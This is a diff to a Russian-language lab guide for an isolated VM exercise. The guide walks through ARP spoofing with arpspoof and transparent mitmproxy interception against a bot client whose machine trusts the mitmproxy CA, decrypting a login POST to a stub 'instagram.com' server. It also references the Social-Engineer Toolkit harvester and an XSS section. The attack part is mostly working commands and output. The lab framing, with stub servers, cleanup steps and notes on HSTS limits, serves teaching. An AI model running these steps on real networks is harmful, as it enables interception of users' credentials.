@@ -4,14 +4,14 @@
 |---|---|---|---|
 | Шлюз + интернет | `10.10.0.254` | T1 | **никто** — «мир»: чужой роутер, DHCP, чужие серверы |
 | Атакующий | `10.10.0.66` | T2 | **только эта машина — твоя** |
-| Жертва | `10.10.0.10` | T3 | живой пользователь: сам открывает сайты и вводит пароль |
+| Жертва (бот) | `10.10.0.10` | T3 | обычный клиент: бот ходит на инсту и логинится |
 
-Вся атака выполняется на T2. T1 — имитация «мира», T3 — имитация поведения пользователя.
+Вся атака выполняется на T2. T1 — имитация «мира» (в 2.2 и 2.3 он ещё играет сервер-заглушку), T3 — имитация клиента.
 
 ## Инструменты (однократно, в VM)
 
 ```sh
-apt-get install -y dsniff tcpdump mitmproxy curl openssl iputils-ping iptables python3-venv libatomic1
+apt-get install -y dsniff tcpdump mitmproxy curl openssl iputils-ping iptables python3-venv libatomic1 libnss3-tools
 git clone --depth 1 https://github.com/trustedsec/social-engineer-toolkit.git /opt/set
 python3 -m venv /tmp/set-venv && /tmp/set-venv/bin/pip install -r /opt/set/requirements.txt
 python3 -m venv /tmp/pw && /tmp/pw/bin/pip install playwright && /tmp/pw/bin/playwright install --with-deps chromium
@@ -40,7 +40,7 @@ iptables -t nat -A POSTROUTING -s 10.10.0.0/24 ! -o $BR -j MASQUERADE
 iptables -I FORWARD 1 -i $BR -o eth0 -s 10.10.0.0/24 -j ACCEPT
 iptables -I FORWARD 2 -i eth0 -o $BR -d 10.10.0.0/24 -m conntrack --ctstate RELATED,ESTABLISHED -j ACCEPT
 
-# DNS: жертве — имитация DHCP; себе — настройка своего хоста
+# DNS: клиенту — имитация DHCP; себе — настройка своего хоста
 mkdir -p /etc/netns/atk /etc/netns/vic
 echo "nameserver 1.1.1.1" > /etc/netns/atk/resolv.conf
 echo "nameserver 1.1.1.1" > /etc/netns/vic/resolv.conf
@@ -49,7 +49,7 @@ echo "nameserver 1.1.1.1" > /etc/netns/vic/resolv.conf
 ## Терминалы
 
 ```sh
-# T1 — «мир» (нужен только в 2.3)
+# T1 — «мир» (нужен в 2.2 и 2.3)
 colima ssh -- sudo -i
 # T2 — атакующий
 colima ssh -- sudo ip netns exec atk bash
@@ -87,21 +87,55 @@ ip neigh show 10.10.0.254
 
 ---
 
-## 2.2 arpspoof + mitmproxy в браузере: жертва ничего не ставит, только открывает сайт и вводит пароль
+## 2.2 arpspoof + mitmproxy: перехват бота, ходящего на instagram, расшифрованный POST с паролем
 
-Жертва открывает **настоящий Instagram** в браузере и вводит пароль на тестовой форме. Два честных исхода: обычный браузер отвергает подменённый сертификат (защита TLS), но невнимательная жертва, кликнув «всё равно продолжить» на обычном сайте, отдаёт пароль атакующему. POST уходит на публичный тестовый полигон `httpbin.org` — на чужой реальный сервис ничего не отправляем.
+Задание — про **бота**. Бот — это автоматизированный браузер (Chromium): он открывает `instagram.com` и сам вводит логин/пароль в форму. Машина бота настроена доверять CA mitmproxy — как корпоративный ПК с TLS-прокси, — поэтому подменённый сертификат браузер принимает без предупреждений. «Инста» — сервер-заглушка на T1 с именем `instagram.com` и формой логина: на чужой реальный сервис мы ничего не отправляем, механизм от этого не меняется.
+
+**T1 — сервер-заглушка «instagram.com»:**
+
+```sh
+mkdir -p /tmp/lab2site
+openssl req -x509 -newkey rsa:2048 -nodes \
+  -keyout /tmp/lab2site/key.pem -out /tmp/lab2site/cert.pem -days 1 \
+  -subj "/CN=instagram.com" \
+  -addext "subjectAltName=DNS:instagram.com,DNS:www.instagram.com,IP:10.10.0.254" >/dev/null 2>&1
+
+cat >/tmp/insta-clone.py <<'EOF'
+import http.server, ssl
+PAGE = """<html><body><h1>Instagram</h1>
+<form method="post" action="/login">
+<input name="username"><input name="password" type="password">
+<button>Log in</button></form></body></html>"""
+class H(http.server.BaseHTTPRequestHandler):
+    def do_GET(self):
+        body = PAGE.encode()
+        self.send_response(200)
+        self.send_header("Content-Type", "text/html")
+        self.end_headers()
+        self.wfile.write(body)
+    def do_POST(self):
+        self.rfile.read(int(self.headers.get("Content-Length", 0)))
+        body = b"<html><body>Welcome back</body></html>"
+        self.send_response(200)
+        self.send_header("Content-Type", "text/html")
+        self.end_headers()
+        self.wfile.write(body)
+    def log_message(self, *a): pass
+httpd = http.server.ThreadingHTTPServer(("0.0.0.0", 443), H)
+ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
+ctx.load_cert_chain("/tmp/lab2site/cert.pem", "/tmp/lab2site/key.pem")
+httpd.socket = ctx.wrap_socket(httpd.socket, server_side=True)
+httpd.serve_forever()
+EOF
+python3 /tmp/insta-clone.py
+```
 
 **T2 — логгер, отравление ARP, перехват:**
 
 ```sh
 cat >/tmp/mitm-post.py <<'EOF'
 from mitmproxy import http
-seen = 0
 def request(flow: http.HTTPFlow):
-    global seen
-    if "instagram" in flow.request.pretty_host and seen < 6:
-        seen += 1
-        print("DECRYPTED %s %s" % (flow.request.method, flow.request.pretty_url), flush=True)
     if flow.request.method == "POST":
         print("MITM_POST %s %s" % (flow.request.pretty_url, flow.request.get_text()), flush=True)
 EOF
@@ -115,105 +149,87 @@ iptables -t nat -A PREROUTING -i v-atk -p tcp --dport 443 -j REDIRECT --to-port 
 mitmdump --mode transparent --listen-port 8080 --ssl-insecure -s /tmp/mitm-post.py
 ```
 
-**T3 — жертва: проверить кеш и сертификат** (подождать ~5 c после arpspoof):
+**T3 — машина бота: DNS и доверие CA** (бот — автоматизированный браузер; его машина настроена доверять CA mitmproxy, как корпоративный ПК с TLS-прокси):
+
+```sh
+mkdir -p /etc/netns/vic
+printf '10.10.0.254 instagram.com\n' >/etc/netns/vic/hosts   # имитация DNS: имя ведёт к «инсте»
+
+mkdir -p $HOME/.pki/nssdb
+certutil -d sql:$HOME/.pki/nssdb -N --empty-password 2>/dev/null
+certutil -d sql:$HOME/.pki/nssdb -A -t "C,," -n mitmproxy -i /root/.mitmproxy/mitmproxy-ca-cert.pem
+```
+
+**T3 — проверка кеша и подменённого сертификата** (подождать ~5 c после arpspoof):
 
 ```sh
 ip neigh show 10.10.0.254
 # 10.10.0.254 ... lladdr 92:15:dd:f7:8f:11   ← MAC атакующего
 
-# подменённый сертификат, который mitmproxy отмолотил на лету (от имени жертвы)
-openssl s_client -connect www.instagram.com:443 -servername www.instagram.com </dev/null 2>/dev/null \
-  | openssl x509 -noout -issuer -subject -dates
-# issuer=CN = mitmproxy, O = mitmproxy
-# subject=CN = *.www.instagram.com, O = "Meta Platforms, Inc."
-# notBefore=... 2026 GMT — свежий: mitmproxy выпустил его прямо сейчас
+openssl s_client -connect 10.10.0.254:443 -servername instagram.com </dev/null 2>/dev/null \
+  | openssl x509 -noout -issuer -subject
+# issuer=CN = mitmproxy, O = mitmproxy   ← сертификат отмолотил mitmproxy на лету
+# subject=CN = instagram.com
 ```
 
-Вывод: жертва идёт на настоящий instagram.com, но сертификат ей выдал mitmproxy — сгенерировал на лету и подписал своим ключом. Оригинальный ключ Instagram не нужен: подменяется цепочка доверия.
-
-**Сравнение с настоящим сертификатом (в T1, напрямую, без атаки):**
+**T3 — браузер-бот открывает instagram.com и вводит логин/пароль:**
 
 ```sh
-openssl s_client -connect www.instagram.com:443 -servername www.instagram.com </dev/null 2>/dev/null \
-  | openssl x509 -noout -issuer -subject -dates
-# issuer=... DigiCert Global G2 ...
-# subject=CN = *.www.instagram.com, O = "Meta Platforms, Inc."
-# notBefore=Sep ... 2026 — выпущен давно
-```
-
-Разница видна глазами: настоящий подписан DigiCert и выпущен давно; подменённый подписан `mitmproxy` и выпущен «только что». mitmproxy делает это сам: при первом запуске он создал свой CA в `/root/.mitmproxy/`, при каждом соединении во время arpspoof подключается к настоящему серверу, копирует subject/SAN его сертификата и отмолотил клон, подписанный своим ключом. Никаких openssl-команд от атакующего не требуется — `ls -la /root/.mitmproxy/` показывает CA, который mitmproxy поддерживает сам.
-
-**T3 — браузер жертвы (нормальный такой, ничего не устанавливает):**
-
-```sh
-cat >/tmp/bot-browser.py <<'EOF'
-import sys
+cat >/tmp/bot-login.py <<'EOF'
 from playwright.sync_api import sync_playwright
-INSECURE = len(sys.argv) > 1 and sys.argv[1] == "proceed"
-args = ["--no-sandbox"] + (["--ignore-certificate-errors"] if INSECURE else [])
 with sync_playwright() as p:
-    b = p.chromium.launch(args=args)
+    b = p.chromium.launch(args=["--no-sandbox"])
     pg = b.new_page()
-    if not INSECURE:
-        # обычный браузер: жертва открыла инсту
-        try:
-            pg.goto("https://www.instagram.com/", timeout=30000)
-            print("INSTAGRAM_OPENED title=%r" % pg.title())
-        except Exception as e:
-            print("BROWSER_REJECTED instagram.com: %s" % str(e).replace("\n", " ")[:150])
-    # жертва открывает форму входа на обычном сайте
-    try:
-        pg.goto("https://httpbin.org/forms/post", timeout=30000)
-        pg.fill("input[name=custname]", "victim")
-        pg.fill("textarea[name=comments]", "Hunter2!")
-        pg.click("button")
-        pg.wait_for_load_state()
-        print("FORM_SENT url=%s" % pg.url)
-    except Exception as e:
-        print("BROWSER_REJECTED httpbin.org: %s" % str(e).replace("\n", " ")[:150])
+    pg.goto("https://instagram.com/", timeout=30000)
+    print("PAGE_OPENED title=%r" % pg.title())
+    pg.fill("input[name=username]", "bot")
+    pg.fill("input[name=password]", "SuperSecret123")
+    pg.click("button")
+    pg.wait_for_load_state()
+    print("LOGGED_IN body=%r" % pg.inner_text("body")[:40])
     b.close()
 EOF
 
 env PLAYWRIGHT_BROWSERS_PATH=/home/nikitamorozov.guest/.cache/ms-playwright \
-  /tmp/pw/bin/python /tmp/bot-browser.py
+  /tmp/pw/bin/python /tmp/bot-login.py
 ```
 
-Ожидаемо — браузер сам отверг подмену (так TLS и защищает):
+Ожидаемо:
 
 ```text
-BROWSER_REJECTED instagram.com: ... net::ERR_CERT_AUTHORITY_INVALID ...
-BROWSER_REJECTED httpbin.org: ... net::ERR_CERT_AUTHORITY_INVALID ...
+PAGE_OPENED title='Instagram'
+LOGGED_IN body='Welcome back'
 ```
 
-На instagram.com кнопки «всё равно продолжить» вообще нет: сайт в HSTS preload Chromium — браузер жёстко блокирует, жертва не может «решить довериться». Поэтому пароль настоящей инсты через «голый» ARP+MITM не получить.
+**Экран T2** — расшифрованный POST с паролем:
 
-**T3 — невнимательная жертва кликнула «всё равно продолжить» на обычном сайте:**
+```text
+MITM_POST https://instagram.com/login username=bot&password=SuperSecret123
+```
+
+Бот вошёл, ничего не заметив: подменённый сертификат для него «валиден», ведь его машина доверяет CA mitmproxy. mitmproxy сделал это сам: свой CA он создал при первом запуске (`ls -la /root/.mitmproxy/`), при каждом соединении копирует subject настоящего сертификата и отмолотил клон, подписанный своим ключом. Оригинальный ключ Instagram не нужен — подменяется цепочка доверия.
+
+Сравнение с настоящим сертификатом инсты (в T1, напрямую, без атаки):
 
 ```sh
-env PLAYWRIGHT_BROWSERS_PATH=/home/nikitamorozov.guest/.cache/ms-playwright \
-  /tmp/pw/bin/python /tmp/bot-browser.py proceed
+openssl s_client -connect www.instagram.com:443 -servername www.instagram.com </dev/null 2>/dev/null \
+  | openssl x509 -noout -issuer -subject -dates
+# issuer=... DigiCert ..., notBefore=Sep ... 2026 — выпущен давно
 ```
 
-(`proceed` = `--ignore-certificate-errors` — автоматизированный аналог клика по «небезопасно, но продолжить».)
+Разница глазами: настоящий подписан DigiCert, подменённый — `mitmproxy`.
 
-Ожидаемо: `FORM_SENT url=https://httpbin.org/post` — форма с паролем отправлена из браузера.
+**Граница атаки.** Живой человек в обычном браузере так не пройдёт: instagram.com в preload-списке Chrome и Firefox, и кнопки «довериться» нет (скриншоты реального Firefox: `private/ff-instagram.png` — «You can't add an exception to visit this site»; `private/ff-httpbin.png` — у обычного сайта кнопка «Accept the Risk» есть, и невнимательная жертва продолжит). Задание про бота — и бот с доверенным CA расшифровывается полностью: TLS защищает ровно до тех пор, пока клиент не принимает чужой сертификат.
 
-**Экран T2** — атакующий видит расшифрованный POST:
-
-```text
-MITM_POST https://httpbin.org/post custname=victim&custtel=&custemail=&delivery=&comments=Hunter2%21
-```
-
-`Hunter2%21` — это `Hunter2!` (форма URL-кодирует `!`): пароль в открытом виде.
-
-Смысл: против обычного браузера «голый» ARP+mitmproxy не проходит — браузер отвергает сертификат, а на инсте даже кнопки «продолжить» нет (preload). Утечка происходит, когда пользователь сам кликает «продолжить» на предупреждении — ровно то, что делают живые жертвы на обычных сайтах. Тихий перехват без предупреждений возможен только если CA атакующего уже в доверенных (корпоративный TLS-inspection или зловред) — но это уже компрометация хоста, а не сетевая атака. Мобильное приложение Instagram дополнительно применяет pinning.
-
-**T2 — стоп:** `Ctrl-C`, затем:
+**Стоп.** T2: `Ctrl-C`, затем:
 
 ```sh
 iptables -t nat -D PREROUTING -i v-atk -p tcp --dport 443 -j REDIRECT --to-port 8080
 pkill arpspoof
 ```
+
+T3: `rm -f /etc/netns/vic/hosts; certutil -d sql:$HOME/.pki/nssdb -D -n mitmproxy`.
+T1: `pkill -f insta-clone.py`.
 
 ---
 
@@ -223,12 +239,9 @@ XSS на реальном Instagram проводить нельзя, поэто�
 
 **T1 — «сервер Instagram» с уязвимым параметром `bio`:**
 
+*Если сервер из 2.2 ещё работает — сначала остановите его: `pkill -f insta-clone.py`.*
+
 ```sh
-mkdir -p /tmp/lab2site
-openssl req -x509 -newkey rsa:2048 -nodes \
-  -keyout /tmp/lab2site/key.pem -out /tmp/lab2site/cert.pem -days 1 \
-  -subj "/CN=instagram.com" \
-  -addext "subjectAltName=DNS:instagram.com,DNS:www.instagram.com,IP:10.10.0.254"
 echo "10.10.0.254 instagram.com" >> /etc/hosts   # имитация DNS
 
 cat >/tmp/xss-site.py <<'EOF'
@@ -331,7 +344,7 @@ cat /opt/set/src/logs/harvester.log
 pkill arpspoof; pkill mitmdump; pkill -f setoolkit
 iptables -t nat -D PREROUTING -i v-atk -p tcp --dport 443 -j REDIRECT --to-port 8080 2>/dev/null
 # T1
-pkill -f xss-site.py
+pkill -f insta-clone.py; pkill -f xss-site.py
 # T3
 ip neigh del 10.10.0.254 dev v-vic 2>/dev/null
 # стенд целиком
